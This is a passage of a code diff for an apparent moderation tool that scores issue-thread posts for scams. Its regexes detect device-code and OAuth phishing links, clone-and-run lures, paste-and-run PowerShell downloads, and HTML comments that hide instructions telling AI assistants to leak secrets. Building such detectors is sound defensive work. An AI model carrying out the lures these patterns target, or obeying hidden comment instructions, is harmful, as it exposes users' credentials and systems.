+  if (adParts.some(recoversCoins)) hits.add('coin-recovery');
   if (callsNumber(ad)) hits.add('phone-scam');
   if (/\bgithub\.com\/login\/oauth\/authorize\b[^\s]{0,40}\bclient_id=/i.test(text)) hits.add('oauth-link');
   if (/\b(?:github\.com\/login\/device|microsoft\.com\/devicelogin|microsoft\.com\/link)\b/i.test(text) && /\b[A-Z0-9]{4}-?[A-Z0-9]{4,5}\b/.test(text) && /\b(?:enter|code|use)\b/i.test(text)) hits.add('device-code');
 
-  for (const m of text.matchAll(new RegExp(`\\[([^\\]\\n]{4,200})\\]\\(\\s{0,3}<?${TARGET}`, 'gi'))) {
+  for (const m of text.matchAll(new RegExp(`\\[([^\\]\\n]{4,600})\\]\\(\\s{0,3}<?${TARGET}`, 'gi'))) {
     const shown = /^[\s*_`]{0,5}(?:https?:\/\/|www\.)((?:[a-z0-9-]{1,63}\.){1,5}[a-z]{2,24})(?=[/:?#\s]|[\s*_`]{0,5}$)/i.exec(m[1])
-      ?? /^[\s*_`]{0,5}((?:[a-z0-9-]{1,63}\.){1,4}(?:com|org|net|io|dev|gov|edu))(?:\/\S{0,200})?[\s*_`]{0,5}$/i.exec(m[1]);
+      ?? /^[\s*_`]{0,5}((?:[a-z0-9-]{1,63}\.){1,4}(?:com|org|net|io|dev|gov|edu))(?:\/\S{0,600})?[\s*_`]{0,5}$/i.exec(m[1]);
     if (!shown) continue;
     try {
       const a = shown[1].toLowerCase().replace(/^www\./, '');
@@ -2301,7 +3177,7 @@ function linkSignals(text, all, repo, isSafe, isOpening, accountAgeDays, title) 
     } catch { /* not a URL */ }
   }
 
-  const clones = [...text.matchAll(/\bgit\s{1,3}clone\s{1,3}(?:-\S{1,20}\s{1,3}){0,4}(https?:\/\/[^\s"'`]{4,300})/gi)];
+  const clones = [...text.matchAll(/\bgit\s{1,3}(?:-c\s{1,3}\S{1,60}\s{1,3}){0,2}clone\s{1,3}(?:-\S{1,60}\s{1,3}(?:(?!-|https?:)\S{1,60}\s{1,3})?){0,6}(https?:\/\/[^\s"'`]{4,300})/gi)];
   if (clones.some((m) => !(repo && m[1].toLowerCase().includes(`/${repo}`))) && /\btrust\s{1,3}(?:the\s{1,3})?(?:authors?|workspace|folder)|\b(?:run|double-?click)\s{1,3}(?:the\s{1,3})?(?![a-z]:\\|\/)\S{1,40}\.(?:exe|bat|cmd|ps1|sh)\b/i.test(text)) hits.add('clone-and-run');
   if (mentions.size >= 8 && outside.length) hits.add('mass-mention');
   return hits;
@@ -2317,14 +3193,14 @@ function agentSignals(raw, visible, comments, title, isSafe) {
   for (const c of comments) {
     // in pieces that overlap, or a long introduction would hide what follows
     for (let at = 0; at < c.length && !hits.has('hidden-instructions'); at += 19_000) {
-      const t = clean(c.slice(at, at + 20_000));
+      const t = narrow(clean(c.slice(at, at + 20_000)));
       if (AGENT.test(t) || COMMENT_SECRET.test(t) || asksForSecret(t)) hits.add('hidden-instructions');
       else for (const id of commandSignals(t, isSafe)) if (DANGER.has(id)) hits.add('hidden-instructions');
     }
   }
   // <|system|> next to print(token) is somebody's program
-  const prose = visible.replace(/(`{3,}|~{3,})[\s\S]*?(?:\1|$)/g, ' ').replace(/^[ \t]{0,3}>.*$/gm, ' ').replace(/<\|\w{1,20}\|>/g, ' ');
-  if (orders(prose, new RegExp(AGENT, 'gi'), 50).some((m) => AGENT_SECRET.test(prose.slice(Math.max(0, m.index - 600), m.index + 800)))) hits.add('agent-secret');
+  const prose = notQuoted(withoutFences(visible)).replace(/<\|\w{1,20}\|>/g, ' ');
+  if (orders(prose, new RegExp(AGENT, 'gi')).some((m) => AGENT_SECRET.test(prose.slice(Math.max(0, m.index - 600), m.index + 800)))) hits.add('agent-secret');
   else if (ordersAgent(prose) || SHOW_ENV.test(title ?? '')) hits.add('agent-secret');
   if (AGENT.test(visible)) hits.add('agent-instructions');
   return hits;
@@ -2344,22 +3220,38 @@ function byOutsider(path) {
   return OUTSIDER_PATH.test(plain) || SHORT_COMMIT.test(plain);
 }
 
+// what an explanation of an attack calls the other side. No other name may match, because anybody can buy evil-fix.com
+const MADE_UP = /^(?:www\.)?(?:attacker|evil)\.com$/;
+
+/** Addresses by their host, so that a link is held against a few of them and not against all. */
+const byHost = (list) => {
+  const hosts = new Map();
+  for (const x of list) {
+    const entry = x.toLowerCase().replace(/^https?:\/\//, '');
+    const host = entry.split('/', 1)[0];
+    hosts.set(host, [...(hosts.get(host) ?? []), entry]);
+  }
+  return hosts;
+};
+const KNOWN_HOSTS = byHost(INSTALLERS);
+
 function trustCheck({ repo, allow = [], learned = [] }) {
-  const entries = [...INSTALLERS, ...allow].map((x) => x.toLowerCase().replace(/^https?:\/\//, ''));
+  const known = [KNOWN_HOSTS, byHost(allow)];
   const exact = new Set(learned);
-  const matches = (entry, host, full) => {
-    if (!entry.includes('/')) return host === entry;
+  const matches = (entry, full) => {
+    if (!entry.includes('/')) return true;
     if (entry.endsWith('*')) return full.startsWith(entry.slice(0, -1));
     return full === entry || (full.startsWith(entry) && (entry.endsWith('/') || /^[/.]/.test(full.slice(entry.length))));
   };
   return (u) => {
     if (u.username || u.password) return false;
+    if (MADE_UP.test(u.hostname)) return true;
     const path = u.pathname.toLowerCase();
     const onGitHub = u.hostname === 'github.com' || u.hostname === 'raw.githubusercontent.com';
     if (onGitHub && byOutsider(path)) return false;
     if (onGitHub && repo && path.startsWith(`/${repo}/`)) return true;
     const full = u.hostname + path;
-    return exact.has(full.replace(/\/$/, '')) || entries.some((e) => matches(e, u.hostname, full));
+    return exact.has(full.replace(/\/$/, '')) || known.some((hosts) => hosts.get(u.hostname)?.some((e) => matches(e, full)));
   };
 }
 
@@ -2387,7 +3279,7 @@ function installAddresses(readme) {
 }
 
 /** The text as the page shows it, with every link written out. */
-const readable = (shown) => plainLinks(decoded(clean(shown)));
+const readable = (shown) => plainLinks(settleFences(decoded(clean(shown))));
 
 /**
  * Score one post.
@@ -2401,47 +3293,64 @@ const readable = (shown) => plainLinks(decoded(clean(shown)));
 function analyze(body, ctx = {}) {
   const raw = String(body ?? '').slice(0, MAX_INPUT);
   // HTML comments are invisible on the page, but AI assistants do read them
-  const { shown, comments } = splitComments(raw);
-  const { text, disguised } = readable(shown);
+  const { shown, comments } = splitComments(raw, true);
+  const { text: spaced, disguised } = readable(openAlerts(shown));
+  // the page shows one space where the source has many, and only what looks for a command out of view needs all of them
+  const text = narrow(spaced);
+  const title = narrow(ctx.title ?? '');
   const repo = (ctx.repo ?? '').toLowerCase();
   const isSafe = trustCheck({ ...ctx, repo });
 
   const hits = new Set();
+  // the ways to read a text have most of their lines in common
+  const judged = new Map();
+  const judge = (seg) => {
+    if (!judged.has(seg)) judged.set(seg, [...commandSignals(seg, isSafe)]);
+    return judged.get(seg);
+  };
   const look = (t) => {
-    const segs = segments(plainSigns(t));
-    const ids = segs.flatMap((seg) => [...commandSignals(seg, isSafe)]);
-    return ids.some((id) => DANGER.has(id)) ? ids : [...ids, ...steppedSignals(segs, isSafe)];
+    const written = segments(plainSigns(t));
+    const ways = [written, ...[asCmd, asShell].map((as) => written.map(as)).filter((segs) => segs.some((seg, n) => seg !== written[n]))];
+    const ids = ways.flatMap((segs) => segs.flatMap(judge));
+    return ids.some((id) => DANGER.has(id)) ? ids : [...ids, ...ways.flatMap((segs) => [...steppedSignals(segs, isSafe)])];
   };
   // the reader copies what the page shows, so i<b></b>rm is irm
   const scan = (t) => {
-    const page = withoutMarks(withoutTags(t));
+    const page = plainLinks(withoutMarks(withoutTags(t))).text;
     return page === t ? look(t) : [...new Set([...look(t), ...look(page)])];
   };
-  for (const id of scan(text)) hits.add(id);
-  const outside = parseUrls(text).filter((u) => !isSafe(u) && !privateIp(u.hostname) && u.hostname !== 'localhost');
-  for (const id of linkSignals(text, outside, repo, isSafe, ctx.isOpening, ctx.accountAgeDays, ctx.title)) hits.add(id);
+  for (const id of scan(spaced)) hits.add(id);
+  const strange = (t) => parseUrls(t).filter((u) => !isSafe(u) && !privateIp(u.hostname) && u.hostname !== 'localhost');
+  const lookAtLinks = (t, urls) => linkSignals(t, urls, repo, isSafe, ctx.isOpening, ctx.accountAgeDays, title);
+  for (const id of lookAtLinks(text, strange(text))) hits.add(id);
+  // and the same words once more without their bold print
+  const plain = withoutStyle(withoutTitles(text));
+  if (plain !== text) for (const id of lookAtLinks(plain, strange(plain))) if (id !== 'mass-mention') hits.add(id);
   if (disguised) hits.add('disguised-link');
-  for (const id of agentSignals(raw, text, comments, ctx.title, isSafe)) hits.add(id);
+  const named = inOneForm(text);
+  if (named !== text) for (const way of new Set([named, withoutStyle(withoutTitles(named))])) for (const id of lookAtLinks(way, strange(way))) if (id !== 'mass-mention') hits.add(id);
+  for (const id of agentSignals(raw, text, comments, title, isSafe)) hits.add(id);
+  if (plain !== text) for (const id of agentSignals('', plain, [], '', isSafe)) hits.add(id);
   const words = foldLookalikes(text);
-  if (asksToPaste(words) && ([...hits].some((id) => DANGER.has(id)) || BROWSER_PASTE.test(text))) hits.add('paste-and-run');
+  if (([...hits].some((id) => DANGER.has(id)) || BROWSER_PASTE.test(text)) && asksToPaste(words)) hits.add('paste-and-run');
 
   // asks for a review only, so it never helps to hide a post
   if (ctx.isThreadAuthor || ctx.isRelease || [...hits].some((id) => DANGER.has(id))) for (const id of ['patched-build', 'fix-archive', 'odd-archive']) hits.delete(id);
-  const prose = text.replace(/(`{3,}|~{3,})[\s\S]*?(?:\1|$)/g, ' ').replace(/`[^`\n]{0,2000}`/g, ' ');
+  const prose = withoutFences(text).replace(/`[^`\n]{0,2000}`/g, ' ');
   // tools keep notes in HTML comments, and those are full of quotes and semicolons
   const inComment = (c) => [SUBSTITUTED, BODY_CODE, BODY_PIPE, PACKED_ENV].some((re) => re.test(c));
-  if (TITLE_CODE.test(ctx.title ?? '') || TITLE_BREAK.test(ctx.title ?? '') || SUBSTITUTED.test(ctx.title ?? '') || REF_CODE.test(ctx.ref ?? '')
-    || BODY_CODE.test(prose) || BODY_PIPE.test(prose) || PACKED_ENV.test(prose) || comments.some((c) => inComment(clean(c)))) hits.add('workflow-code');
+  if (TITLE_CODE.test(title) || TITLE_BREAK.test(title) || SUBSTITUTED.test(title) || REF_CODE.test(ctx.ref ?? '')
+    || BODY_CODE.test(prose) || BODY_PIPE.test(prose) || PACKED_ENV.test(prose) || comments.some((c) => inComment(narrow(clean(c))))) hits.add('workflow-code');
   const isContent = (id) => RULE[id].kind === 'content';
   if (![...hits].some(isContent)) return { score: 0, signals: [], hold: null };
 
   if (asksToRun(words)) hits.add('run-request');
   if (claimsFix(words) || sameHere(words)) hits.add('fix-claim');
   // npm and other tools print "critical security vulnerability" into every log
-  if (URGENT.test(prose) || says('alert', prose)) hits.add('urgent-alert');
+  if ([prose, withoutStyle(prose)].some((t) => URGENT.test(t) || says('alert', t))) hits.add('urgent-alert');
   // a new account is only interesting when the post is trying to sell something
   if (ctx.previousBody != null && (ctx.editDelaySeconds ?? 0) >= 3600
-    && !scan(readable(splitComments(String(ctx.previousBody).slice(0, MAX_INPUT)).shown).text).some((id) => DANGER.has(id))) hits.add('edited-in');
+    && !scan(readable(openAlerts(splitComments(String(ctx.previousBody).slice(0, MAX_INPUT), true).shown)).text).some((id) => DANGER.has(id))) hits.add('edited-in');
   // developers post install commands all day long, somebody new handing one over deserves a look
   const bare = !hits.has('workflow-code') && [...hits].some((id) => DANGER.has(id)) && ![...hits].some((id) => LURE.has(id) || DISGUISE.has(id));
   const visitor = !ctx.isOpening && !ctx.isThreadAuthor && !ctx.isRelease;
@@ -2454,13 +3363,14 @@ function analyze(body, ctx = {}) {
   if (ctx.repeated) hits.add('repeated-text');
   // Known installers and the ones in the README do not get this far. It needs no words, so it works in every language.
   if (bare && visitor && typeof ctx.accountAgeDays === 'number' && hits.has('ps-download-run')
-    && text.split('\n').some((l) => {
-      const m = /^[ \t]{0,3}>/.test(l) || l.length > 4000 ? null : RUNS_AT_ONCE.exec(l);
-      if (!m) return false;
-      // the address of the command, and not one that the sentence around it mentions
-      const inside = parseUrls(m[0]);
-      const urls = inside.length ? inside : parseUrls(l.slice(m.index)).slice(0, 1);
-      return !urls.length || urls.some((u) => !isSafe(u));
+    && [text, plain].some((t) => {
+      const joined = onLines(withoutQuotes(t));
+      return [...joined.matchAll(RUNS_AT_ONCE)].some((m) => {
+        // the address of the command, and not one that the sentence around it mentions
+        const inside = parseUrls(m[0]);
+        const urls = inside.length ? inside : parseUrls(joined.slice(m.index, m.index + 4000).split('\n')[0]).slice(0, 1);
+        return !urls.length || urls.some((u) => !isSafe(u));
+      });
     })) hits.add('unknown-script');
 
   const signals = [...hits].map((id) => ({ id, points: RULE[id].points, text: RULE[id].text })).sort((a, b) => b.points - a.points);
@@ -2474,25 +3384,29 @@ function analyze(body, ctx = {}) {
   function reasonToHold() {
     if (ctx.isThreadAuthor) return 'own-thread';
     // a long text with a link and a password in it can be somebody's log
-    if (hits.has('archive-password') && prose.length >= 3000) return 'evidence';
+    if (hits.has('archive-password') && inSight(prose).length >= 3000) return 'evidence';
     const danger = [...hits].filter((id) => DANGER.has(id));
-    const unquoted = text.replace(/^[ \t]{0,3}>.*$/gm, '');
-    const own = unquoted.replace(/(`{3,}|~{3,})[\s\S]*?(?:\1|$)/g, ' ').replace(/`[^`\n]{0,2000}`/g, ' ');
-    if (warns(text) && (!sellsIt(own) || warnsOfThis(own))) return 'warning';
-    const said = own.replace(/["“”„«»][^"“”„«»\n]{0,300}["“”„«»]/g, ' ');
-    if (doubts(own) && !SELF_SOLD.test(said)) return 'question';
+    const inOwnWords = (t) => withoutFences(withoutQuotes(t)).replace(/`[^`\n]{0,2000}`/g, ' ');
+    const unquoted = withoutQuotes(text), own = inOwnWords(text);
     const dangerIn = (t) => {
-      const left = new Set([...scan(t), ...linkSignals(t, parseUrls(t), repo, isSafe, ctx.isOpening, ctx.accountAgeDays, ctx.title)]);
+      const left = new Set([...scan(t), ...[...new Set([t, inOneForm(t)].flatMap((x) => [x, withoutStyle(x)]))].flatMap((x) => [...lookAtLinks(x, parseUrls(x))])]);
       return danger.some((id) => left.has(id));
     };
+    // a warning that is folded away has warned nobody, unless the command is folded away with it
+    const sight = withoutUnseen(text), unfolded = withoutFolded(sight);
+    const visible = unfolded === sight || !dangerIn(unfolded) ? sight : unfolded;
+    const shown = inOwnWords(visible);
+    if (warns(visible) && (!sellsIt(own) || warnsOfThis(shown))) return 'warning';
+    const said = shown.replace(/["“”„«»][^"“”„«»\n]{0,300}["“”„«»]/g, ' ');
+    if (doubts(shown) && !SELF_SOLD.test(said)) return 'question';
     if (danger.length && unquoted !== text && !dangerIn(unquoted)) {
       // a real quote brings the sales talk along, a lure only dresses its command up as one
-      const quoted = text.match(/^[ \t]{0,3}>.*$/gm).join('\n').replace(/^[ \t]{0,3}>[ \t]?/gm, '');
+      const quoted = [...text.matchAll(QUOTE_LINES)].filter((m) => !m[1]).map((m) => m[0]).join('\n').replace(/^[ \t]{0,3}>[ \t]?/gm, '');
       if (!(claimsFix(own) && asksToRun(own)) || claimsFix(quoted) || asksToRun(quoted)) return 'quote';
     }
     // only what follows the mail header is quoted, and a reply has its own words above it
     const mail = MAIL_REPLY.exec(text);
-    if (mail && /\p{L}{2}/u.test(text.slice(0, mail.index)) && !dangerIn(text.slice(0, mail.index))) return 'quote';
+    if (mail && MAIL_REPLY.test(visible) && /\p{L}{2}/u.test(text.slice(0, mail.index)) && !dangerIn(text.slice(0, mail.index))) return 'quote';
     // Somebody who opens an issue with nothing but the command is more likely to complain about it than to sell it.
     if (!danger.length || !has(PROOF) || !(has(LURE) || (isCovert(hits) && !ctx.isOpening))) return 'evidence';
     // A new account alone proves little. "Same error, I installed it like this" is what newcomers write.
